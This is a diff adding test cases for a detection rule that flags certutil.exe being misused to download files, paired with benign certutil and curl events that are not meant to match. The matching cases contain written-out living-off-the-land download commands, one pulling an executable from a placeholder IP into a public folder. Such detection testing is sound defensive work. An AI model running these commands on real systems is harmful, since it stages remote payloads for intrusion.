@@ -1,0 +1,13 @@
+rule: 3607b954-211b-495b-ac68-eeb39733037e
+match:
+  - name: urlcache download
+    event: {Image: 'C:\Windows\System32\certutil.exe', CommandLine: 'certutil.exe -urlcache -split -f http://203.0.113.9/a.exe C:\Users\Public\a.exe', ParentImage: 'C:\Windows\System32\cmd.exe'}
+  - name: verifyctl download, upper-case flag
+    event: {Image: 'C:\Windows\System32\certutil.exe', CommandLine: 'certutil -VerifyCTL -f -split https://example.org/x.dat', ParentImage: 'C:\Windows\System32\cmd.exe'}
+no_match:
+  - name: hashing a local file
+    event: {Image: 'C:\Windows\System32\certutil.exe', CommandLine: 'certutil -hashfile C:\Temp\setup.msi SHA256', ParentImage: 'C:\Windows\System32\cmd.exe'}
+  - name: clearing the url cache, no URL
+    event: {Image: 'C:\Windows\System32\certutil.exe', CommandLine: 'certutil -urlcache * delete', ParentImage: 'C:\Windows\System32\cmd.exe'}
+  - name: another program with the same arguments
+    event: {Image: 'C:\Windows\System32\curl.exe', CommandLine: 'curl.exe -o a.zip https://example.org/urlcache/a.zip', ParentImage: 'C:\Windows\System32\cmd.exe'}
